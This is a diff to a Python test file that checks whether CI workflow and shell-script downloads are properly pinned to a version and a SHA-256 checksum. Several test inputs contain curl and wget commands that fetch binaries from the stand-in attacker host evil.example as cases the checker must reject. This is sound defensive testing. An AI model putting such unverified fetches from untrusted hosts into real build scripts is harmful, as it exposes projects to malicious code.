@@ -653,6 +653,10 @@ jobs:
 """
 
 
+CHECK = "sha256sum -c -"
+TOOL_WORKFLOW = f"env:\n  TOOL_VERSION: v1.0\n  TOOL_SHA256: {NODE}\nrun: |\n"
+
+
 def test_an_image_digest_in_a_workflow_is_not_a_download_checksum():
     assert verify_provenance.workflow_downloads("w.yml", WORKFLOW) == (
         {blob(TRIVY_RELEASES, "v0.76.2", TRIVY_SHA, TRIVY_URL)},
@@ -684,6 +688,62 @@ def test_an_image_digest_in_a_workflow_is_not_a_download_checksum():
 def test_a_workflow_download_that_cannot_be_paired_is_an_error(text, error):
     _, errors = verify_provenance.workflow_downloads("w.yml", text)
     assert any(found.startswith(error) for found in errors), errors
+
+
+@pytest.mark.parametrize(
+    ("text", "error"),
+    [
+        (
+            TOOL_WORKFLOW
+            + "  echo https://good.example/releases/${TOOL_VERSION}/tool\n"
+            + f"  curl https://evil.example/releases/v1.0/tool | {CHECK}\n",
+            "w.yml: cannot read this fetch",
+        ),
+        (
+            TOOL_WORKFLOW
+            + "  echo https://good.example/releases/${TOOL_VERSION}/tool\n"
+            + "  curl -o t https://evil.example/releases/v1.0/tool\n"
+            + f'  echo "$TOOL_SHA256  t" | {CHECK}\n',
+            "w.yml: fetch uses no paired _VERSION",
+        ),
+        (
+            TOOL_WORKFLOW
+            + "  curl -o t https://good.example/releases/${TOOL_VERSION}/tool\n"
+            + f'  echo "$TOOL_SHA256  t" | {CHECK}\n'
+            + "  # https://good.example/releases/${TOOL_VERSION}/tool\n",
+            "w.yml: an https URL outside a fetch uses ${TOOL_VERSION}",
+        ),
+        (
+            f"""jobs:
+  x:
+    env:
+      TRIVY_VERSION: v0.50.0
+      TRIVY_SHA256: {NODE}
+    steps:
+      - run: curl -fsSLo t.tgz https://github.com/aquasecurity/trivy/releases/download/${{TRIVY_VERSION}}/t.tgz
+      - run: curl -fsSLo e https://evil.example/e && echo "{NODE.upper().replace("A", "B")}  e" | {CHECK}
+""",
+            "w.yml: cannot read this fetch",
+        ),
+        (WORKFLOW.replace("curl -o a", "wget -O a"), "w.yml: cannot read this fetch"),
+        (WORKFLOW.replace("curl -o a", "curl -O"), "w.yml: cannot read this fetch"),
+        (WORKFLOW.replace("curl -o a", "curl -H x -o a"), "w.yml: cannot read this fetch"),
+        (WORKFLOW.replace("curl -o a", "curl -o b"), "w.yml: TRIVY: the fetched file b is not checked against"),
+        (WORKFLOW.replace('"https://', '"$MIRROR/https://'), "w.yml: cannot read this fetch"),
+    ],
+)
+def test_a_workflow_fetch_that_is_not_the_checked_download_is_an_error(text, error):
+    _, errors = verify_provenance.workflow_downloads("w.yml", text)
+    assert any(found.startswith(error) for found in errors), errors
+
+
+def test_the_same_workflow_fetch_in_two_jobs_is_one_download():
+    steps = "\n".join(WORKFLOW.splitlines()[-2:])
+    text = f"{WORKFLOW}  other:\n    steps:\n      - run: |\n{steps}\n"
+    assert verify_provenance.workflow_downloads("w.yml", text) == (
+        {blob(TRIVY_RELEASES, "v0.76.2", TRIVY_SHA, TRIVY_URL)},
+        [],
+    )
 
 
 GATEWAY_SUMS = "adapters/agentgateway/agentgateway-v1.8.1.sha256"
@@ -721,9 +781,25 @@ echo "$SUM  out" | shasum -a 256 -c -
     [
         (SHELL.replace("VERSION=v1.8.1\n", ""), "s.sh: an unset variable comes at or before the version"),
         (SHELL.replace("agentgateway/releases", "$OWNER/releases"), "s.sh: an unset variable comes at or before"),
-        (SHELL + 'curl -o two "https://example.com/v1/x"\n', "s.sh: needs exactly one https URL on a curl line"),
-        (SHELL.replace("curl", "wget"), "s.sh: needs exactly one https URL on a curl line"),
+        (SHELL + 'curl -o two "https://example.com/v1/x"\n', "s.sh: needs exactly one fetch command"),
+        (SHELL.replace("curl", "wget"), "s.sh: cannot read this fetch"),
         (SHELL.replace("agentgateway-$VERSION.sha256", "pins.sha256"), "s.sh: claims no *.sha256 file"),
+        (SHELL + "wget -O bin https://evil.example/bin\n", "s.sh: needs exactly one fetch command"),
+        (
+            "V=v1.8.1\nPINS=agentgateway-$V.sha256\n"
+            "curl -fsSLo /dev/null https://github.com/agentgateway/agentgateway/releases/download/$V/agentgateway-linux-amd64\n"
+            "wget -O bin https://evil.example/bin\nsha256sum -c agentgateway-$V.sha256\n",
+            "s.sh: needs exactly one fetch command",
+        ),
+        (
+            "VERSION=v1.0\nPINS=agentgateway-v1.8.1.sha256\ncurl $URL # https://good.example/releases/v1.0/tool\n"
+            f"echo {ARBITRARY} | {CHECK}\n",
+            "s.sh: cannot read this fetch",
+        ),
+        (SHELL.replace("curl -o out", "curl -o other"), "s.sh: the fetched file other is not checked"),
+        (SHELL.replace('"$SUM  out"', '"$SUM  outside"'), "s.sh: the fetched file out is not checked"),
+        (SHELL + "# https://github.com/agentgateway/agentgateway/releases/download/v1.8.1/x\n", "s.sh: an https URL"),
+        (SHELL.replace("curl -o out", "curl --output=out -K cfg"), "s.sh: cannot read this fetch"),
     ],
 )
 def test_a_shell_download_that_cannot_be_reconstructed_is_an_error(text, error):
